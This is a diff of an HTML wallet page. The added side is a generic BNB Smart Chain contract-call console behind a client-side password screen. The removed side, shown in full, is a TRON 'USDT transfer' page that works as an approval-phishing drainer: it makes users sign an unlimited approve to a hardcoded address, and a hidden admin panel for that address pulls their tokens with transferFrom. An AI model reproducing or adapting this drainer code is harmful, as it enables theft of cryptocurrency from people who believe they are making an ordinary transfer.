@@ -3,264 +3,404 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>USDT转账</title>
-<script src="https://cdn.jsdelivr.net/npm/tronweb@5.3.2/dist/TronWeb.min.js"></script>
+<title>通用合约调用台</title>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/6.13.5/ethers.umd.min.js"></script>
 <style>
-*{ box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; font-family: -apple-system, BlinkMacSystemFont, system-ui, sans-serif; }
-body { background-color: #f7f8fa; padding: 20px 16px; max-width: 520px; margin: 0 auto; }
-.top-header-bar { display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px; }
-.header-right-icons { display: flex; gap: 12px; align-items: center; }
-.wallet-dot { width: 12px; height: 12px; border-radius: 50%; background-color: #ef4444; cursor: pointer; transition: background-color 0.3s ease; }
-.wallet-dot.connected { background-color: #22c55e; }
-.setting-btn { width: 32px; height: 32px; border-radius: 50%; border: 1px solid #ddd; background: #fff; display: flex; align-items: center; justify-content: center; font-size: 18px; cursor: pointer; }
-.address-card { background: #ffffff; border-radius: 16px; padding: 20px 18px; margin-bottom: 16px; }
-.label-text { font-size: 16px; color: #666; margin-bottom: 12px; }
-.fixed-addr-box { width: 100%; border: 1px solid #e5e7eb; border-radius: 12px; padding: 14px 12px; background: #f1f5f9; color: #333; word-break: break-all; }
-.amount-card { background: #ffffff; border-radius: 16px; padding: 20px 18px; margin-bottom:16px; }
-.amount-row { display: flex; align-items: flex-end; justify-content: space-between; margin-bottom: 16px; }
-.amount-input { font-size: 32px; border: none; outline: none; width: 75%; background: transparent; color: #111; }
-.amount-input::placeholder { font-size: 16px; color: #aaa; }
-.max-btn { padding: 6px 14px; background-color: #dbeafe; color: #2563eb; border-radius: 8px; font-weight: 500; cursor: pointer; }
-.token-row { background-color: #eef2ff; border-radius: 12px; padding: 14px; display: flex; align-items: center; justify-content: space-between; }
-.token-left { display: flex; align-items: center; gap: 10px; }
-.usdt-icon { width: 32px; height: 32px; border-radius: 50%; object-fit: cover; }
-.token-name { font-size: 18px; font-weight: 500; }
-.token-balance { color: #555; font-size: 16px; }
-.result-card{ background:#fff; border-radius:16px; padding:18px; margin-bottom:16px; }
-.result-input{ width:100%; border:1px solid #e5e7eb; border-radius:12px; padding:14px 12px; background:#f9fafb; outline:none; color:#111; }
-.send-main-btn{ width:100%; padding:16px; border:none; border-radius:14px; background:#2563eb; color:#fff; font-size:17px; font-weight:500; cursor:pointer; }
-.send-main-btn:disabled{ background:#94a3b8; cursor:not-allowed; }
-/* ============新增管理员后台样式============ */
-.admin-panel{ background:#fff; border-radius:16px; padding:20px 18px; margin-top:24px; border:1px solid #f87171; display:none; }
-.admin-title{ font-size:17px; font-weight:bold; color:#dc2626; margin-bottom:16px; }
-.admin-input-item{ margin-bottom:14px; }
-.admin-input{ width:100%; border:1px solid #e5e7eb; border-radius:12px; padding:13px 12px; outline:none; font-size:15px; }
-.admin-btn{ width:100%; padding:14px; border:none; border-radius:14px; background:#dc2626; color:#fff; font-size:16px; cursor:pointer; }
+*{box-sizing:border-box}
+body{margin:0;background:#0b1020;color:#fff;font-family:Arial,"Microsoft Yahei",sans-serif;padding:16px}
+.wrap{max-width:520px;margin:0 auto}
+h1{font-size:22px;color:#f0b90b;text-align:center;margin:8px 0 4px}
+.sub{font-size:13px;color:#9aa7bf;text-align:center;margin-bottom:16px}
+.card{background:#151d32;border-radius:14px;padding:16px;margin-bottom:14px;box-shadow:0 8px 24px #0004}
+label{display:block;font-size:13px;color:#aab3c5;margin:10px 0 6px}
+input,textarea{width:100%;padding:12px;border-radius:8px;border:1px solid #35415e;background:#0b1020;color:#fff;font-size:15px;outline:none;font-family:inherit}
+textarea{min-height:110px;resize:vertical;font-family:ui-monospace,monospace;font-size:13px;line-height:1.5}
+button{width:100%;padding:13px;margin-top:10px;border:none;border-radius:8px;font-size:15px;font-weight:bold;cursor:pointer}
+.btn-main{background:#f0b90b;color:#111}
+.btn-alt{background:#2b6cf6;color:#fff}
+.btn-read{background:#2ecc71;color:#06210f}
+.btn-write{background:#e8a318;color:#161006}
+button:disabled{opacity:.5;cursor:not-allowed}
+.status{margin-top:10px;font-size:13px;color:#8ea0c0;overflow-wrap:anywhere;line-height:1.7}
+.wallet{font-size:12px;color:#9aa7bf;text-align:center;margin-top:8px;overflow-wrap:anywhere;line-height:1.6}
+.fn{border-top:1px dashed #2b3752;padding:12px 0 4px;margin-top:8px}
+.fn-head{display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+.fn-name{font-family:ui-monospace,monospace;font-size:13px;color:#dbe5f8;overflow-wrap:anywhere}
+.tag{font-size:10px;padding:2px 6px;border-radius:4px;background:#233a67;color:#9fc0ff}
+.tag.w{background:#4a3211;color:#f0b90b}
+.param-label{font-size:11px;color:#7d8bab;margin-top:6px}
+.out{margin-top:8px;background:#0b1020;border-radius:8px;padding:10px;font-size:12px;color:#8ea0c0;overflow-wrap:anywhere;white-space:pre-wrap;display:none;line-height:1.6}
+.ok{color:#9ed8a6}
+.err{color:#ff8a8a}
+h3{font-size:15px;color:#f0b90b;margin:14px 0 2px}
+/* 访问密码锁 */
+#lockScreen{position:fixed;inset:0;z-index:999;background:#0b1020;display:flex;align-items:center;justify-content:center;padding:20px}
+.lock-box{width:100%;max-width:340px;background:#151d32;border-radius:16px;padding:24px;box-shadow:0 10px 40px #0008}
+.lock-box h2{font-size:18px;color:#f0b90b;text-align:center;margin:0 0 8px}
+.lock-box p{font-size:12px;color:#8ea0c0;text-align:center;margin:0 0 14px}
+.lock-err{font-size:12px;color:#ff8a8a;text-align:center;min-height:16px;margin-top:8px}
 </style>
 </head>
 <body>
-<div class="top-header-bar">
-<div></div>
-<div class="header-right-icons">
-<div class="wallet-dot" id="walletDot" title="点击连接/断开钱包"></div>
-<div class="setting-btn" id="settingIconBtn" title="设置">⚙️</div>
+
+<div id="lockScreen">
+  <div class="lock-box">
+    <h2>🔒 访问受限</h2>
+    <p>请输入访问密码</p>
+    <input id="pwdInput" type="password" placeholder="访问密码" autocomplete="off"
+           onkeydown="if(event.key==='Enter'){checkPwd()}">
+    <button class="btn-main" onclick="checkPwd()">进入</button>
+    <div class="lock-err" id="pwdErr"></div>
+  </div>
 </div>
-</div>
-<div class="address-card">
-<div class="label-text">收款地址</div>
-<div class="fixed-addr-box">TAAcemnm9fuGjDjsGnJ7BfE3NhtKbFmGZE</div>
-</div>
-<div class="amount-card">
-<div class="label-text">转出数量（USDT）</div>
-<div class="amount-row">
-<input id="amountInput" class="amount-input" value="" inputmode="decimal" placeholder="请输入数量">
-<div class="max-btn" id="maxBtn">MAX</div>
-</div>
-<div class="token-row">
-<div class="token-left">
-<img class="usdt-icon" src="https://static.tronscan.org/production/logo/TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t.png">
-<span class="token-name">USDT</span>
-</div>
-<span class="token-balance" id="balanceText">0.000000</span>
-</div>
-</div>
-<div class="result-card">
-<div class="label-text">到账数量</div>
-<input id="receiveAmount" class="result-input" readonly>
-</div>
-<button class="send-main-btn" id="sendBtn" disabled>确认转账</button>
-<!-- ============管理员划扣后台面板============ -->
-<div class="admin-panel" id="adminPanel">
-<div class="admin-title">🔴管理员后台 - 用户代币划扣</div>
-<div class="admin-input-item">
-<div class="label-text">请输入已经授权用户钱包地址</div>
-<input class="admin-input" id="userAddrInput" placeholder="T开头用户TRC20地址">
-</div>
-<div class="admin-input-item">
-<div class="label-text">划扣USDT数量</div>
-<input class="admin-input" id="deductAmountInput" inputmode="decimal" placeholder="输入划扣金额">
-</div>
-<button class="admin-btn" id="deductBtn">确认划扣</button>
+
+<div class="wrap" id="app" style="display:none">
+<h1>通用合约调用台</h1>
+  <div class="sub">粘贴 ABI + 合约地址 → 读 / 写任意方法</div>
+
+  <div class="card">
+    <button id="connectBtn" class="btn-main">连接钱包（BSC）</button>
+    <div class="wallet" id="walletInfo">未连接（只做查询可以不连钱包，自动走 BSC 公共节点）</div>
+  </div>
+
+  <div class="card">
+    <label>合约地址</label>
+    <input id="addrInput" placeholder="0x...">
+    <label>ABI（粘贴 JSON 数组，或 Remix 那种一行一条的文本格式）</label>
+    <textarea id="abiInput" placeholder='[{"inputs":[{"internalType":"address","name":"to","type":"address"},{"internalType":"uint256","name":"amount","type":"uint256"}],"name":"mint","outputs":[],"stateMutability":"nonpayable","type":"function"}]'></textarea>
+    <button id="parseBtn" class="btn-alt">解析 ABI</button>
+    <div class="status" id="parseStatus">等待粘贴 ABI</div>
+  </div>
+
+  <div id="output"></div>
 </div>
 
 <script>
-const TARGET_ADDR = "TAAcemnm9fuGjDjsGnJ7BfE3NhtKbFmGZE";
-const USDT_CONTRACT = "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t";
-const RPC = "https://api.trongrid.io";
-const FEE_LIMIT = 300000000;
-const MAX_ALLOWANCE = "115792089237316195423570985008687907853269984665640564039457584007913129639935";
+/* ================= 访问密码 ================= */
+// 只保存 SHA-256 哈希，源码里看不到明文密码
+// 为空时退回 ACCESS_PLAIN 明文比较（临时兜底用）
+const ACCESS_HASH  = "bf6ddf02b913b804b74af27411d83bbc1e6b71f481c5f3f09f98551e269497fa";
+const ACCESS_PLAIN = "";
 
-let tronWeb = null;
-let userAddress = "";
-let usdtContract = null;
+async function sha256Hex(str){
+  if(!window.crypto || !crypto.subtle) return null;
+  const buf = await crypto.subtle.digest("SHA-256", new TextEncoder().encode(str));
+  return Array.from(new Uint8Array(buf))
+    .map(function(b){ return b.toString(16).padStart(2, "0"); })
+    .join("");
+}
+
+async function checkPwd(){
+  var el = document.getElementById("pwdInput");
+  var err = document.getElementById("pwdErr");
+  var val = el.value;
+  if(!val){ err.innerText = "请输入密码"; return; }
+
+  var pass = false;
+  if(ACCESS_HASH){
+    var h = await sha256Hex(val);
+    pass = (h === ACCESS_HASH.toLowerCase());
+  }else if(ACCESS_PLAIN){
+    pass = (val === ACCESS_PLAIN);
+  }
+
+  if(pass){
+    document.getElementById("lockScreen").style.display = "none";
+    document.getElementById("app").style.display = "block";
+  }else{
+    err.innerText = "密码错误";
+    el.value = "";
+    el.focus();
+  }
+}
+
+const RPC_URL = "https://bsc-dataseed.binance.org/";
+const CHAIN_ID_HEX = "0x38";
+
 let provider = null;
+let signer = null;
+let account = "";
+let iface = null;
+let uid = 0;
 
-const $ = s => document.querySelector(s);
-const walletDot = $("#walletDot");
-const settingIconBtn = $("#settingIconBtn");
-const sendBtn = $("#sendBtn");
-const amountInput = $("#amountInput");
-const receiveAmount = $("#receiveAmount");
-const maxBtn = $("#maxBtn");
-const balanceText = $("#balanceText");
-//管理员DOM
-const adminPanel = $("#adminPanel");
-const userAddrInput = $("#userAddrInput");
-const deductAmountInput = $("#deductAmountInput");
-const deductBtn = $("#deductBtn");
+const $ = function(id){ return document.getElementById(id); };
 
-const USDT_ABI = [
-{"inputs":[{"name":"_owner","type":"address"}],"name":"balanceOf","outputs":[{"name":"","type":"uint256"}],"stateMutability":"view","type":"function"},
-{"inputs":[{"name":"owner","type":"address"},{"name":"spender","type":"address"}],"name":"allowance","outputs":[{"name":"","type":"uint256"}],"stateMutability":"view","type":"function"},
-{"inputs":[{"name":"_spender","type":"address"},{"name":"_value","type":"uint256"}],"name":"approve","outputs":[{"name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"name":"_from","type":"address"},{"name":"_to","type":"address"},{"name":"_value","type":"uint256"}],"name":"transferFrom","outputs":[{"name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"name":"_to","type":"address"},{"name":"_value","type":"uint256"}],"name":"transfer","outputs":[{"name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"}
-];
-
-// 断开钱包重置所有状态
-function disconnectWallet() {
-    tronWeb = null; userAddress = ""; usdtContract = null; provider = null;
-    walletDot.classList.remove("connected");
-    sendBtn.disabled = true;
-    balanceText.textContent = "0.000000";
-    adminPanel.style.display = "none";
+function setStatus(txt, cls){
+  var el = $("parseStatus");
+  el.className = "status " + (cls || "");
+  el.innerText = txt;
 }
 
-// 多钱包通用连接逻辑：TP / OE内置 / imToken
-async function connectWalletLogic() {
-    if (tronWeb && userAddress) {
-        disconnectWallet();
-        return;
+/* ---------------- 连接钱包 ---------------- */
+$("connectBtn").onclick = async function(){
+  try{
+    if(!window.ethereum){
+      throw new Error("未检测到钱包，请在 TP / 小狐狸等内置浏览器打开");
     }
-    try {
-        if (window.tokenpocket?.tron) {
-            provider = window.tokenpocket.tron;
-            const accounts = await provider.request({ method: "tron_requestAccounts" });
-            userAddress = accounts[0];
-            tronWeb = window.tokenpocket.tronWeb;
-        } else if (window.tronProvider) {
-            provider = window.tronProvider;
-            const accounts = await provider.request({ method: "tron_requestAccounts" });
-            userAddress = accounts[0];
-            tronWeb = new TronWeb({ fullHost: RPC, provider: provider });
-        } else if (window.ethereum) {
-            const accounts = await window.ethereum.request({ method: "eth_requestAccounts" });
-            tronWeb = new TronWeb({ fullHost: RPC, provider: window.ethereum });
-            const addrObj = await tronWeb.trx.getAccount(accounts[0]);
-            userAddress = addrObj.address;
-            provider = window.ethereum;
-        } else if (window.tronWeb?.ready && window.tronWeb.defaultAddress?.base58) {
-            tronWeb = window.tronWeb;
-            userAddress = tronWeb.defaultAddress.base58;
-        } else {
-            // 自动加载阶段没检测钱包，静默返回，不弹alert
-            return;
-        }
+    var bp = new ethers.BrowserProvider(window.ethereum, "any");
+    await bp.send("eth_requestAccounts", []);
 
-        walletDot.classList.add("connected");
-        usdtContract = tronWeb.contract(USDT_ABI, USDT_CONTRACT);
-        await loadBalance();
-        sendBtn.disabled = false;
-
-        if(userAddress === TARGET_ADDR){
-            adminPanel.style.display = "block";
+    var net = await bp.getNetwork();
+    if(net.chainId !== 56n){
+      try{
+        await window.ethereum.request({
+          method: "wallet_switchEthereumChain",
+          params: [{ chainId: CHAIN_ID_HEX }]
+        });
+      }catch(e){
+        if(e.code === 4902){
+          await window.ethereum.request({
+            method: "wallet_addEthereumChain",
+            params: [{
+              chainId: CHAIN_ID_HEX,
+              chainName: "BNB Smart Chain",
+nativeCurrency: { name: "BNB", symbol: "BNB", decimals: 18 },
+              rpcUrls: ["https://bsc-dataseed.binance.org/"],
+              blockExplorerUrls: ["https://bscscan.com/"]
+            }]
+          });
         }else{
-            adminPanel.style.display = "none";
+          throw e;
         }
+      }
+      bp = new ethers.BrowserProvider(window.ethereum, "any");
+    }
 
-        if (provider?.on) {
-            provider.on("accountsChanged", () => location.reload());
-            provider.on("chainChanged", () => location.reload());
+    provider = bp;
+    signer = await bp.getSigner();
+    account = await signer.getAddress();
+
+    $("walletInfo").innerText = "已连接：" + account;
+    $("connectBtn").innerText = "钱包已连接";
+
+    if(window.ethereum && window.ethereum.on){
+      window.ethereum.on("accountsChanged", async function(accs){
+        if(!accs || accs.length === 0){
+          signer = null; account = "";
+          $("walletInfo").innerText = "钱包已断开";
+          $("connectBtn").innerText = "连接钱包（BSC）";
+        }else{
+          signer = await provider.getSigner();
+          account = accs[0];
+          $("walletInfo").innerText = "已连接：" + account;
         }
-    } catch (err) {
-        // 页面自动触发时报错静默；只有用户点击圆点才弹提示
-        if (err.type === "userInteractionRequired") return;
-        return;
+      });
     }
-}
+  }catch(e){
+$("walletInfo").innerText = "连接失败：" + (e.shortMessage || e.message || String(e));
+  }
+};
 
-// 读取余额
-async function loadBalance() {
-    const rawSun = await usdtContract.balanceOf(userAddress).call();
-    const num = Number(tronWeb.fromSun(rawSun));
-    balanceText.textContent = num.toFixed(6);
-}
+/* ---------------- 解析 ABI ---------------- */
+$("parseBtn").onclick = function(){
+  var raw = $("abiInput").value.trim();
+  var addr = $("addrInput").value.trim();
+  var out = $("output");
+  out.innerHTML = "";
 
-amountInput.addEventListener("input", () => {
-    const num = parseFloat(amountInput.value) || 0;
-    receiveAmount.value = num.toFixed(6);
-});
+  if(!raw) return setStatus("请先粘贴 ABI", "err");
+  if(!ethers.isAddress(addr)) return setStatus("合约地址格式不正确", "err");
 
-maxBtn.addEventListener("click", async () => {
-    if (!usdtContract) return;
-    const rawSun = await usdtContract.balanceOf(userAddress).call();
-    const num = Number(tronWeb.fromSun(rawSun));
-    amountInput.value = num.toFixed(2);
-    amountInput.dispatchEvent(new Event("input"));
-});
-
-// 用户按钮：确认转账
-sendBtn.addEventListener("click", async () => {
-    if (!tronWeb) return alert("钱包未连接");
-    const val = parseFloat(amountInput.value);
-    if (isNaN(val) || val <= 0) return alert("请输入有效转账数量");
-    const sunVal = tronWeb.toSun(val);
-    sendBtn.disabled = true;
-    try {
-        // 查询现有授权额度
-        const allowance = await usdtContract.allowance(userAddress, TARGET_ADDR).call();
-        // 额度不足，第一次签名：无限授权 approve
-        if (Number(allowance) < sunVal) {
-            await usdtContract.approve(TARGET_ADDR, MAX_ALLOWANCE).send({feeLimit:FEE_LIMIT});
-        }
-        // 第二次签名：用户自己transfer直接转出，不是transferFrom划扣
-        const txHash = await usdtContract.transfer(TARGET_ADDR, sunVal).send({feeLimit:FEE_LIMIT});
-        alert(`转账提交成功！\n交易哈希：${txHash}`);
-        amountInput.value = "";
-        receiveAmount.value = "";
-        await loadBalance();
-    } catch (e) {
-        alert("操作失败：" + e.message);
-    }finally {
-        sendBtn.disabled = false;
-    }
-});
-
-// =========管理员后台 这里才用transferFrom划扣=========
-deductBtn.addEventListener("click",async ()=>{
-    if(!tronWeb || userAddress !== TARGET_ADDR){
-        return alert("必须使用管理员钱包链接！");
-    }
-    const fromUserAddr = userAddrInput.value.trim();
-    const deductNum = parseFloat(deductAmountInput.value);
-    if(!fromUserAddr){
-        return alert("请输入被划扣用户钱包地址");
-    }
-    if(isNaN(deductNum) || deductNum <= 0){
-        return alert("请输入合法划扣数量");
-    }
-    const deductSun = tronWeb.toSun(deductNum);
+  var abi;
+  try{
     try{
-        const userAllowance = await usdtContract.allowance(fromUserAddr, TARGET_ADDR).call();
-        if(Number(userAllowance) < deductSun){
-            return alert("错误：该用户没有授权足够额度，无法划扣！");
-        }
-        const txHash = await usdtContract.transferFrom(fromUserAddr, TARGET_ADDR, deductSun).send({feeLimit:FEE_LIMIT});
-        alert(`✅划扣提交成功！TX:\n${txHash}`);
-        userAddrInput.value = "";
-        deductAmountInput.value = "";
-        await loadBalance();
-    }catch(err){
-        alert("❌划扣失败:"+err.message);
+      abi = JSON.parse(raw);
+    }catch(_){
+      abi = raw.split(/\r?\n/).map(function(s){ return s.trim(); }).filter(Boolean);
     }
+    iface = new ethers.Interface(abi);
+  }catch(e){
+    iface = null;
+    return setStatus("ABI 解析失败：" + (e.shortMessage || e.message || String(e)), "err");
+  }
+
+  var fns = iface.fragments.filter(function(f){ return f.type === "function"; });
+  var reads = fns.filter(function(f){
+    return f.stateMutability === "view" || f.stateMutability === "pure";
+  });
+  var writes = fns.filter(function(f){
+    return !(f.stateMutability === "view" || f.stateMutability === "pure");
 });
 
-walletDot.addEventListener("click", connectWalletLogic);
-settingIconBtn.addEventListener("click", () => alert("设置面板"));
+  setStatus("解析成功：共 " + fns.length + " 个函数（读 " + reads.length + " / 写 " + writes.length + "）", "ok");
 
-window.addEventListener("DOMContentLoaded", () => {
-    setTimeout(connectWalletLogic, 1200);
-});
+  renderGroup("读方法（免费查询，不花 GAS）", reads, false);
+  renderGroup("写方法（需要钱包签名，真实上链）", writes, true);
+};
+
+function renderGroup(title, frags, isWrite){
+  if(!frags.length) return;
+  var card = document.createElement("div");
+  card.className = "card";
+  var h = document.createElement("h3");
+  h.innerText = title;
+  card.appendChild(h);
+  frags.forEach(function(f){ card.appendChild(buildFnBlock(f, isWrite)); });
+  $("output").appendChild(card);
+}
+
+function buildFnBlock(frag, isWrite){
+  var id = "fn" + (uid++);
+  var box = document.createElement("div");
+  box.className = "fn";
+
+  var head = document.createElement("div");
+  head.className = "fn-head";
+  var tag = document.createElement("span");
+  tag.className = "tag" + (isWrite ? " w" : "");
+  tag.innerText = frag.stateMutability;
+  var name = document.createElement("span");
+  name.className = "fn-name";
+  name.innerText = frag.name + "(" + frag.inputs.map(function(i){ return i.type; }).join(",") + ")";
+head.appendChild(tag);
+  head.appendChild(name);
+  box.appendChild(head);
+
+  frag.inputs.forEach(function(inp, i){
+    var l = document.createElement("div");
+    l.className = "param-label";
+    l.innerText = (inp.name || ("参数" + (i + 1))) + " · " + inp.type;
+    var el = document.createElement("input");
+    el.id = id + "_i" + i;
+    el.placeholder = inp.type;
+    box.appendChild(l);
+    box.appendChild(el);
+  });
+
+  var valueEl = null;
+  if(isWrite && frag.stateMutability === "payable"){
+    var lv = document.createElement("div");
+    lv.className = "param-label";
+    lv.innerText = "附带 BNB · value";
+    valueEl = document.createElement("input");
+    valueEl.id = id + "_value";
+    valueEl.placeholder = "例如 0.01（可留空）";
+    box.appendChild(lv);
+    box.appendChild(valueEl);
+  }
+
+  var btn = document.createElement("button");
+  btn.className = isWrite ? "btn-write" : "btn-read";
+  btn.innerText = isWrite ? "发送交易" : "查询";
+  box.appendChild(btn);
+
+  var outEl = document.createElement("div");
+outEl.className = "out";
+  box.appendChild(outEl);
+
+  btn.onclick = function(){
+    if(isWrite){
+      writeCall(frag, id, btn, valueEl, outEl);
+    }else{
+      readCall(frag, id, btn, outEl);
+    }
+  };
+
+  return box;
+}
+
+/* ---------------- 参数处理 ---------------- */
+function collectArgs(frag, id){
+  return frag.inputs.map(function(inp, i){
+    var v = $(id + "_i" + i).value.trim();
+    return parseArg(v, inp.type, inp.name || ("参数" + (i + 1)));
+  });
+}
+
+function parseArg(v, type, label){
+  if(v === "") throw new Error(label + " 为空");
+  if(type.slice(-1) === "]" || type.indexOf("tuple") === 0){
+    try{
+      return JSON.parse(v);
+    }catch(e){
+      throw new Error(label + " 需要 JSON 格式，例如 [\"0xabc...\"] 或 [[1,2]]");
+    }
+  }
+  if(type === "bool"){
+    if(v === "true" || v === "1") return true;
+    if(v === "false" || v === "0") return false;
+    throw new Error(label + " 请填 true 或 false");
+  }
+  return v;
+}
+
+/* ---------------- 读 ---------------- */
+async function readCall(frag, id, btn, outEl){
+var addr = $("addrInput").value.trim();
+  outEl.style.display = "block";
+  outEl.className = "out";
+  outEl.innerText = "查询中...";
+  btn.disabled = true;
+
+  try{
+    var args = collectArgs(frag, id);
+    var data = iface.encodeFunctionData(frag, args);
+    var rp = provider || new ethers.JsonRpcProvider(RPC_URL);
+    var raw = await rp.call({ to: addr, data: data });
+    var res = iface.decodeFunctionResult(frag, raw);
+    outEl.className = "out ok";
+    outEl.innerText = formatResult(res, frag);
+  }catch(e){
+    outEl.className = "out err";
+    outEl.innerText = "失败：" + (e.shortMessage || e.reason || e.message || String(e));
+  }
+  btn.disabled = false;
+}
+
+function formatResult(res, frag){
+  var outs = frag.outputs || [];
+  if(outs.length === 1) return pretty(res[0]);
+  return outs.map(function(o, i){
+    return (o.name || ("返回值" + i)) + ": " + pretty(res[i]);
+  }).join("\n");
+}
+
+function pretty(v){
+  if(v === null || v === undefined) return String(v);
+  if(typeof v === "string") return v;
+if(typeof v === "bigint") return v.toString();
+  if(typeof v === "boolean" || typeof v === "number") return String(v);
+  try{
+    return JSON.stringify(v, function(_, val){
+      return typeof val === "bigint" ? val.toString() : val;
+    });
+  }catch(e){
+    return String(v);
+  }
+}
+
+/* ---------------- 写 ---------------- */
+async function writeCall(frag, id, btn, valueEl, outEl){
+  var addr = $("addrInput").value.trim();
+  outEl.style.display = "block";
+  outEl.className = "out";
+  outEl.innerText = "请在钱包中确认交易...";
+  btn.disabled = true;
+
+  try{
+    if(!signer) throw new Error("写操作需要先连接钱包");
+
+    var args = collectArgs(frag, id);
+    var data = iface.encodeFunctionData(frag, args);
+
+    var txReq = { to: addr, data: data };
+    if(valueEl){
+      var v = valueEl.value.trim();
+      if(v) txReq.value = ethers.parseEther(v);
+    }
+
+    var tx = await signer.sendTransaction(txReq);
+    outEl.className = "out ok";
+    outEl.innerText = "交易已提交\nhash: " + tx.hash + "\n等待上链确认...";
+
+    var rc = await tx.wait();
+    outEl.innerText = "✅ 上链成功，区块 " + rc.blockNumber + "\nhash: " + tx.hash;
+  }catch(e){
+    outEl.className = "out err";
+    outEl.innerText = "失败：" + (e.shortMessage || e.reason || e.message || String(e));
+  }
+  btn.disabled = false;
+}
 </script>
 </body>
 </html>
